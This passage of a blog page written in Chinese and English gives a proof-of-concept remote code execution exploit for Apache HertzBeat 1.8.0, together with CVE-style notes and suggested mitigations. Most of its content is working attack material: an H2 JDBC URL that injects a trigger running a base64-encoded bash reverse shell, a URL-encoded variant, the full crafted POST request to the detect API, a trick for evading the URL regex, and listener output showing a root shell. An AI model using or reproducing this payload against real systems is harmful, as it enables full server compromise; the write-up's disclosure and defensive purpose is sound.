class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPassword&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshShareConnection&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:true&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPrivateKey&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPrivateKeyPassphrase&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;]&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p>Full request below.</p>
+<p><code>org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect#constructDatabaseUrl</code></p>
+<p>This method calls <code>recursiveDecode(cleanedUrl)</code> to decode the URL.</p>
+<p>After sending the request, a reverse shell is obtained on <code>192.0.2.1:9001</code>.</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs shell">nc -l 9001<br>sh: 0: can&#x27;t access tty; job control turned off<br><span class="hljs-meta prompt_"># </span><span class="language-bash"><span class="hljs-built_in">id</span></span><br>uid=0(root) gid=0(root) groups=0(root)<br><span class="hljs-meta prompt_"># </span><span class="language-bash"><span class="hljs-built_in">whoami</span></span><br>root<br><span class="hljs-meta prompt_"># </span><span class="language-bash"><span class="hljs-built_in">ls</span></span><br>apache-hertzbeat-1.8.0.jar<br>bin<br>config<br>data<br>define<br>dist<br>ext-lib<br>lib<br>LICENSE<br>licenses<br>logs<br>NOTICE<br>README.md<br></code></pre></td></tr></table></figure>
+
+<h3 id="0x04-Additional-Details-CVE-Report"><a href="#0x04-Additional-Details-CVE-Report" class="headerlink" title="0x04 Additional Details (CVE Report)"></a>0x04 Additional Details (CVE Report)</h3><p><strong>CWE</strong>: CWE-78 (OS Command Injection)</p>
+<p><strong>Attack Vector</strong>: Remote (network). Requires authenticated access to the backend monitor detect API and the ability to submit a crafted JDBC URL.</p>
+<p><strong>Impact</strong>: Backend remote command execution under the privileges of the Hertzbeat service process, leading to full system compromise.</p>
+<p><strong>Severity (suggested)</strong>: High (RCE).</p>
+<p><strong>Affected Component</strong>: <code>org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect#constructDatabaseUrl</code> and <code>#getConnection</code>.</p>
+<p><strong>Affected Versions</strong>: Tested on hertzbeat-1.8.0; earlier versions are likely affected if they share the same URL validation logic.</p>
+<p><strong>Suggested Mitigations</strong>:</p>
+<ul>
+<li>Enforce a strict allowlist of JDBC schemes and disallow H2 <code>init</code>&#x2F;<code>trigger</code> features.</li>
+<li>Reject comment-based whitespace bypasses and normalize input before validation.</li>
+<li>Avoid recursive decoding or limit to a single safe decode pass.</li>
+<li>Restrict who can access the detect API and validate URLs server-side with a secure parser.</li>
+</ul>
+<h3 id="补充说明"><a href="#补充说明" class="headerlink" title="补充说明"></a>补充说明</h3><p>​	payload在使用base64时，生成的base64字符不能有+符号，如果payload生成的base64包含+号，会被</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">if</span> (!urlLowerCase.matches(<span class="hljs-string">&quot;^jdbc:[a-zA-Z0-9]+:([^\\s;]+)(;[^\\s;]+)*$&quot;</span>)) &#123;<br>       <span class="hljs-keyword">throw</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">IllegalArgumentException</span>(<span class="hljs-string">&quot;Invalid JDBC URL format&quot;</span>);<br>   &#125;<br></code></pre></td></tr></table></figure>
+
+<p>进行匹配到，这里需换下端口号，直到生成的base64字符不包含+号即可绕过检测，触发反弹shell。</p>
+<p>payload</p>
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><code class="hljs shell">///bin/bash -i &gt;&amp; /dev/tcp/127.0.0.1/38888 0&gt;&amp;1<br>jdbc:h2:mem:test;i\nit=CRE\ATE/**/TRI\GGER/**/UNAM4/**/BEFORE/**/SELECT/**/ON/**/INFORMATION_SCHEMA.TABLES/**/AS/**/$$/**/void/**/UNAM4()/**/throws/**/Exception&#123;/**/if(Runtime.getRuntime().exec(\&quot;bash\\u0020-c\\u0020&#123;echo,L2Jpbi9iYXNoIC1pID4mIC9kZXYvdGNwLzEyNy4wLjAuMS8zODg4OCAwPiYx&#125;|&#123;base64,-d&#125;|&#123;bash,-i&#125;\&quot;).isAlive())&#123;&#125;&#125;$$<br><br>//<br>url encoding<br>jdbc:h2:mem:test;%69%5c%6e%69%74%3d%43%52%45%5c%41%54%45%2f%2a%2a%2f%54%52%49%5c%47%47%45%52%2f%2a%2a%2f%55%4e%41%4d%34%2f%2a%2a%2f%42%45%46%4f%52%45%2f%2a%2a%2f%53%45%4c%45%43%54%2f%2a%2a%2f%4f%4e%2f%2a%2a%2f%49%4e%46%4f%52%4d%41%54%49%4f%4e%5f%53%43%48%45%4d%41%2e%54%41%42%4c%45%53%2f%2a%2a%2f%41%53%2f%2a%2a%2f%24%24%2f%2a%2a%2f%76%6f%69%64%2f%2a%2a%2f%55%4e%41%4d%34%28%29%2f%2a%2a%2f%74%68%72%6f%77%73%2f%2a%2a%2f%45%78%63%65%70%74%69%6f%6e%7b%2f%2a%2a%2f%69%66%28%52%75%6e%74%69%6d%65%2e%67%65%74%52%75%6e%74%69%6d%65%28%29%2e%65%78%65%63%28%5c%22%62%61%73%68%5c%5c%75%30%30%32%30%2d%63%5c%5c%75%30%30%32%30%7b%65%63%68%6f%2c%4c%32%4a%70%62%69%39%69%59%58%4e%6f%49%43%31%70%49%44%34%6d%49%43%39%6b%5a%58%59%76%64%47%4e%77%4c%7a%45%79%4e%79%34%77%4c%6a%41%75%4d%53%38%7a%4f%44%67%34%4f%43%41%77%50%69%59%78%7d%7c%7b%62%61%73%65%36%34%2c%2d%64%7d%7c%7b%62%61%73%68%2c%2d%69%7d%5c%22%29%2e%69%73%41%6c%69%76%65%28%29%29%7b%7d%7d%24%24<br></code></pre></td></tr></table></figure>
+
+<p>完整数据包</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/api/monitor/detect</span> <span class="hljs-meta">HTTP/2</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>&lt;target&gt;<br><span class="hljs-attribute">Content-Length</span><span class="hljs-punctuation">: </span>1930<br><span class="hljs-attribute">Sec-Ch-Ua-Platform</span><span class="hljs-punctuation">: </span>&quot;macOS&quot;<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>&lt;REDACTED&gt;<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">Sec-Ch-Ua</span><span class="hljs-punctuation">: </span>&quot;Not.A/Brand&quot;;v=&quot;99&quot;, &quot;Chromium&quot;;v=&quot;136&quot;<br><span class="hljs-attribute">Sec-Ch-Ua-Mobile</span><span class="hljs-punctuation">: </span>?0<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36<br><span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>application/json, text/plain, */*<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Origin</span><span class="hljs-punctuation">: </span>https://&lt;target&gt;<br><span class="hljs-attribute">Sec-Fetch-Site</span><span class="hljs-punctuation">: </span>same-origin<br><span class="hljs-attribute">Sec-Fetch-Mode</span><span class="hljs-punctuation">: </span>cors<br><span class="hljs-attribute">Sec-Fetch-Dest</span><span class="hljs-punctuation">: </span>empty<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>https://&lt;target&gt;/monitors/new?app=postgresql<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br<br><span class="hljs-attribute">Priority</span><span class="hljs-punctuation">: </span>u=1, i<br><br><span class="language-perl">&#123;<span class="hljs-string">&quot;monitor&quot;</span>:&#123;<span class="hljs-string">&quot;intervals&quot;</span>:<span class="hljs-number">60</span>,<span class="hljs-string">&quot;scheduleType&quot;</span>:<span class="hljs-string">&quot;interval&quot;</span>,<span class="hljs-string">&quot;app&quot;</span>:<span class="hljs-string">&quot;postgresql&quot;</span>,<span class="hljs-string">&quot;scrape&quot;</span>:<span class="hljs-string">&quot;static&quot;</span>,<span class="hljs-string">&quot;name&quot;</span>:<span class="hljs-string">&quot;Zealous_Falcon_34MJ&quot;</span>,<span class="hljs-string">&quot;instance&quot;</span>:<span class="hljs-string">&quot;2&quot;</span>&#125;,<span class="hljs-string">&quot;collector&quot;</span>:<span class="hljs-string">&quot;&quot;</span>,<span class="hljs-string">&quot;params&quot;</span>:[&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;host&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-string">&quot;2&quot;</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;port&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">80</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;database&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-string">&quot;test&quot;</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;timeout&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">500</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;url&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-string">&quot;jdbc:h2:mem:test;<span class="hljs-variable">%6</span>9%5c%6e<span class="hljs-variable">%6</span>9<span class="hljs-variable">%7</span>4%3d<span class="hljs-variable">%4</span>3<span class="hljs-variable">%5</span>2<span class="hljs-variable">%4</span>5%5c<span class="hljs-variable">%4</span>1<span class="hljs-variable">%5</span>4<span class="hljs-variable">%4</span>5%2f%2a%2a%2f<span class="hljs-variable">%5</span>4<span class="hljs-variable">%5</span>2<span class="hljs-variable">%4</span>9%5c<span class="hljs-variable">%4</span>7<span class="hljs-variable">%4</span>7<span class="hljs-variable">%4</span>5<span class="hljs-variable">%5</span>2%2f%2a%2a%2f<span class="hljs-variable">%5</span>5%4e<span class="hljs-variable">%4</span>1%4d<span class="hljs-variable">%3</span>4%2f%2a%2a%2f<span class="hljs-variable">%4</span>2<span class="hljs-variable">%4</span>5<span class="hljs-variable">%4</span>6%4f<span class="hljs-variable">%5</span>2<span class="hljs-variable">%4</span>5%2f%2a%2a%2f<span class="hljs-variable">%5</span>3<span class="hljs-variable">%4</span>5%4c<span class="hljs-variable">%4</span>5<span class="hljs-variable">%4</span>3<span class="hljs-variable">%5</span>4%2f%2a%2a%2f%4f%4e%2f%2a%2a%2f<span class="hljs-variable">%4</span>9%4e<span class="hljs-variable">%4</span>6%4f<span class="hljs-variable">%5</span>2%4d<span class="hljs-variable">%4</span>1<span class="hljs-variable">%5</span>4<span class="hljs-variable">%4</span>9%4f%4e%5f<span class="hljs-variable">%5</span>3<span class="hljs-variable">%4</span>3<span class="hljs-variable">%4</span>8<span class="hljs-variable">%4</span>5%4d<span class="hljs-variable">%4</span>1%2e<span class="hljs-variable">%5</span>4<span class="hljs-variable">%4</span>1<span class="hljs-variable">%4</span>2%4c<span class="hljs-variable">%4</span>5<span class="hljs-variable">%5</span>3%2f%2a%2a%2f<span class="hljs-variable">%4</span>1<span class="hljs-variable">%5</span>3%2f%2a%2a%2f<span class="hljs-variable">%2</span>4<span class="hljs-variable">%2</span>4%2f%2a%2a%2f<span class="hljs-variable">%7</span>6%6f<span class="hljs-variable">%6</span>9<span class="hljs-variable">%6</span>4%2f%2a%2a%2f<span class="hljs-variable">%5</span>5%4e<span class="hljs-variable">%4</span>1%4d<span class="hljs-variable">%3</span>4<span class="hljs-variable">%2</span>8<span class="hljs-variable">%2</span>9%2f%2a%2a%2f<span class="hljs-variable">%7</span>4<span class="hljs-variable">%6</span>8<span class="hljs-variable">%7</span>2%6f<span class="hljs-variable">%7</span>7<span class="hljs-variable">%7</span>3%2f%2a%2a%2f<span class="hljs-variable">%4</span>5<span class="hljs-variable">%7</span>8<span class="hljs-variable">%6</span>3<span class="hljs-variable">%6</span>5<span class="hljs-variable">%7</span>0<span class="hljs-variable">%7</span>4<span class="hljs-variable">%6</span>9%6f%6e%7b%2f%2a%2a%2f<span class="hljs-variable">%6</span>9<span class="hljs-variable">%6</span>6<span class="hljs-variable">%2</span>8<span class="hljs-variable">%5</span>2<span class="hljs-variable">%7</span>5%6e<span class="hljs-variable">%7</span>4<span class="hljs-variable">%6</span>9%6d<span class="hljs-variable">%6</span>5%2e<span class="hljs-variable">%6</span>7<span class="hljs-variable">%6</span>5<span class="hljs-variable">%7</span>4<span class="hljs-variable">%5</span>2<span class="hljs-variable">%7</span>5%6e<span class="hljs-variable">%7</span>4<span class="hljs-variable">%6</span>9%6d<span class="hljs-variable">%6</span>5<span class="hljs-variable">%2</span>8<span class="hljs-variable">%2</span>9%2e<span class="hljs-variable">%6</span>5<span class="hljs-variable">%7</span>8<span class="hljs-variable">%6</span>5<span class="hljs-variable">%6</span>3<span class="hljs-variable">%2</span>8%5c<span class="hljs-variable">%2</span>2<span class="hljs-variable">%6</span>2<span class="hljs-variable">%6</span>1<span class="hljs-variable">%7</span>3<span class="hljs-variable">%6</span>8%5c%5c<span class="hljs-variable">%7</span>5<span class="hljs-variable">%3</span>0<span class="hljs-variable">%3</span>0<span class="hljs-variable">%3</span>2<span class="hljs-variable">%3</span>0%2d<span class="hljs-variable">%6</span>3%5c%5c<span class="hljs-variable">%7</span>5<span class="hljs-variable">%3</span>0<span class="hljs-variable">%3</span>0<span class="hljs-variable">%3</span>2<span class="hljs-variable">%3</span>0%7b<span class="hljs-variable">%6</span>5<span class="hljs-variable">%6</span>3<span class="hljs-variable">%6</span>8%6f%2c%4c<span class="hljs-variable">%3</span>2%4a<span class="hljs-variable">%7</span>0<span class="hljs-variable">%6</span>2<span class="hljs-variable">%6</span>9<span class="hljs-variable">%3</span>9<span class="hljs-variable">%6</span>9<span class="hljs-variable">%5</span>9<span class="hljs-variable">%5</span>8%4e%6f<span class="hljs-variable">%4</span>9<span class="hljs-variable">%4</span>3<span class="hljs-variable">%3</span>1<span class="hljs-variable">%7</span>0<span class="hljs-variable">%4</span>9<span class="hljs-variable">%4</span>4<span class="hljs-variable">%3</span>4%6d<span class="hljs-variable">%4</span>9<span class="hljs-variable">%4</span>3<span class="hljs-variable">%3</span>9%6b%5a<span class="hljs-variable">%5</span>8<span class="hljs-variable">%5</span>9<span class="hljs-variable">%7</span>6<span class="hljs-variable">%6</span>4<span class="hljs-variable">%4</span>7%4e<span class="hljs-variable">%7</span>7%4c%7a<span class="hljs-variable">%4</span>5<span class="hljs-variable">%7</span>9%4e<span class="hljs-variable">%7</span>9<span class="hljs-variable">%3</span>4<span class="hljs-variable">%7</span>7%4c%6a<span class="hljs-variable">%4</span>1<span class="hljs-variable">%7</span>5%4d<span class="hljs-variable">%5</span>3<span class="hljs-variable">%3</span>8%7a%4f<span class="hljs-variable">%4</span>4<span class="hljs-variable">%6</span>7<span class="hljs-variable">%3</span>4%4f<span class="hljs-variable">%4</span>3<span class="hljs-variable">%4</span>1<span class="hljs-variable">%7</span>7<span class="hljs-variable">%5</span>0<span class="hljs-variable">%6</span>9<span class="hljs-variable">%5</span>9<span class="hljs-variable">%7</span>8%7d%7c%7b<span class="hljs-variable">%6</span>2<span class="hljs-variable">%6</span>1<span class="hljs-variable">%7</span>3<span class="hljs-variable">%6</span>5<span class="hljs-variable">%3</span>6<span class="hljs-variable">%3</span>4%2c%2d<span class="hljs-variable">%6</span>4%7d%7c%7b<span class="hljs-variable">%6</span>2<span class="hljs-variable">%6</span>1<span class="hljs-variable">%7</span>3<span class="hljs-variable">%6</span>8%2c%2d<span class="hljs-variable">%6</span>9%7d%5c<span class="hljs-variable">%2</span>2<span class="hljs-variable">%2</span>9%2e<span class="hljs-variable">%6</span>9<span class="hljs-variable">%7</span>3<span class="hljs-variable">%4</span>1%6c<span class="hljs-variable">%6</span>9<span class="hljs-variable">%7</span>6<span class="hljs-variable">%6</span>5<span class="hljs-variable">%2</span>8<span class="hljs-variable">%2</span>9<span class="hljs-variable">%2</span>9%7b%7d%7d<span class="hljs-variable">%2</span>4<span class="hljs-variable">%24</span>&quot;</span></span><br><span class="language-perl">&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;enableSshTunnel&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:false&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshHost&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPort&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">22</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshTimeout&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">0</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:<span class="hljs-number">500</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshUsername&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPassword&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshShareConnection&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>,<span class="hljs-string">&quot;paramValue&quot;</span>:true&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPrivateKey&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;,&#123;<span class="hljs-string">&quot;display&quot;</span>:true,<span class="hljs-string">&quot;field&quot;</span>:<span class="hljs-string">&quot;sshPrivateKeyPassphrase&quot;</span>,<span class="hljs-string">&quot;type&quot;</span>:<span class="hljs-number">1</span>&#125;]&#125;</span><br></code></pre></td></tr></table></figure>
+
+<figure class="highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><code class="hljs shell">root@&lt;container&gt;:/opt/hertzbeat# nc -lvnp 38888<br>Listening on 0.0.0.0 38888<br>Connection received on 127.0.0.1 57282<br>bash: cannot set terminal process group (1): Inappropriate ioctl for device<br>bash: no job control in this shell<br>root@&lt;container&gt;:/opt/hertzbeat# pwd<br>pwd<br>/opt/hertzbeat<br>root@&lt;container&gt;:/opt/hertzbeat# ls<br>ls<br>apache-hertzbeat-1.8.0.jar<br>bin<br>config<br>data<br>define<br>dist<br>ext-lib<br>lib<br>LICENSE<br>licenses<br>logs<br>NOTICE<br>README.md<br>root@&lt;container&gt;:/opt/hertzbeat# <br></code></pre></td></tr></table></figure>
+
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+  
+    <div class="post-meta">
+      <i class="iconfont icon-tags"></i>
+      
+        <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90/" class="print-no-link">#漏洞分析</a>
+      
+        <a href="/tags/%E6%BC%8F%E6%B4%9E%E5%A4%8D%E7%8E%B0/" class="print-no-link">#漏洞复现</a>
+      
+    </div>
+  
+</div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>Apache HertzBeat JDBC RCE</div>
+      <div>https://unam4.github.io/2026/12/04/Apache-HertzBeat-JDBC-RCE/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>unam4</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2026年12月4日</div>
+        </div>
+      
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2026/12/04/c3p0-CVE-2026-55153-%E6%8C%96%E6%8E%98/" title="c3p0 CVE-2026-55153 挖掘">
+                        <span class="hidden-mobile">c3p0 CVE-2026-55153 挖掘</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+  <script type="text/javascript">
+    Fluid.utils.loadComments('#comments', function() {
+      var light = 'github-light';
+      var dark = 'github-dark';
+      var schema = document.documentElement.getAttribute('data-user-color-scheme');
+      if (schema === 'dark') {
+        schema = dark;
+      } else {
+        schema = light;
+      }
+      window.UtterancesThemeLight = light;
+      window.UtterancesThemeDark = dark;
+      var s = document.createElement('script');
+      s.setAttribute('src', 'https://utteranc.es/client.js');
+      s.setAttribute('repo', 'unam4/unam4-commect');
+      s.setAttribute('issue-term', 'pathname');
+      
+      s.setAttribute('label', 'utterances');
+      
+      s.setAttribute('theme', schema);
+      s.setAttribute('crossorigin', 'anonymous');
+      document.getElementById('comments').appendChild(s);
+    })
+  </script>
+  <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
+      <div class="modal-body mx-3">
+        <div class="md-form mb-5">
+          <input type="text" id="local-search-input" class="form-control validate">
+          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
+        </div>
+        <div class="list-group" id="local-search-result"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+    
+
+    
+  </main>
+
+  <footer>
+    <div class="footer-inner">
+  
+    <div class="footer-content">
+       <a href="https://hexo.io" target="_blank" rel="nofollow noopener"><span>Hexo</span></a> <i class="iconfont icon-love"></i> <a href="https://github.com/fluid-dev/hexo-theme-fluid" target="_blank" rel="nofollow noopener"><span>Fluid</span></a> 
+    </div>
+  
+  
+    <div class="statistics">
+  
+  
+
+  
+    
+      <span id="busuanzi_container_site_pv" style="display: none">
+        总访问量 
+        <span id="busuanzi_value_site_pv"></span>
+         次
+      </span>
+    
+    
+      <span id="busuanzi_container_site_uv" style="display: none">
+        总访客数 
+        <span id="busuanzi_value_site_uv"></span>
+         人
+      </span>
+    
+    
+  
+</div>
+
+  
+  
+  
+</div>
+
+  </footer>
+
+  <!-- Scripts -->
+  
+  <script  src="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.js" ></script>
+  <link  rel="stylesheet" href="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.css" />
+
+  <script>
+    NProgress.configure({"showSpinner":false,"trickleSpeed":100})
+    NProgress.start()
+    window.addEventListener('load', function() {
+      NProgress.done();
+    })
+  </script>
+
+
+<script  src="https://lib.baomitu.com/jquery/3.6.4/jquery.min.js" ></script>
+<script  src="https://lib.baomitu.com/twitter-bootstrap/4.6.1/js/bootstrap.min.js" ></script>
+<script  src="/js/events.js" ></script>
+<script  src="/js/plugins.js" ></script>
+
+
+  <script  src="https://lib.baomitu.com/typed.js/2.0.12/typed.min.js" ></script>
+  <script>
+    (function (window, document) {
+      var typing = Fluid.plugins.typing;
+      var subtitle = document.getElementById('subtitle');
+      if (!subtitle || !typing) {
+        return;
+      }
+      var text = subtitle.getAttribute('data-typed-text');
+      
+        typing(text);
+      
+    })(window, document);
+  </script>
+
+
+
+
+  
+    <script  src="/js/img-lazyload.js" ></script>
+  
+
+
+
+
+  
+<script>
+  Fluid.utils.createScript('https://lib.baomitu.com/tocbot/4.20.1/tocbot.min.js', function() {
+    var toc = jQuery('#toc');
+    if (toc.length === 0 || !window.tocbot) { return; }
+    var boardCtn = jQuery('#board-ctn');
+    var boardTop = boardCtn.offset().top;
+
+    window.tocbot.init(Object.assign({
+      tocSelector     : '#toc-body',
+      contentSelector : '.markdown-body',
+      linkClass       : 'tocbot-link',
+      activeLinkClass : 'tocbot-active-link',
+      listClass       : 'tocbot-list',
+      isCollapsedClass: 'tocbot-is-collapsed',
+      collapsibleClass: 'tocbot-is-collapsible',
+      scrollSmooth    : true,
+      includeTitleTags: true,
+      headingsOffset  : -boardTop,
+    }, CONFIG.toc));
+    if (toc.find('.toc-list-item').length > 0) {
+      toc.css('visibility', 'visible');
+    }
+
+    Fluid.events.registerRefreshCallback(function() {
+      if ('tocbot' in window) {
+        tocbot.refresh();
+        var toc = jQuery('#toc');
+        if (toc.length === 0 || !tocbot) {
+          return;
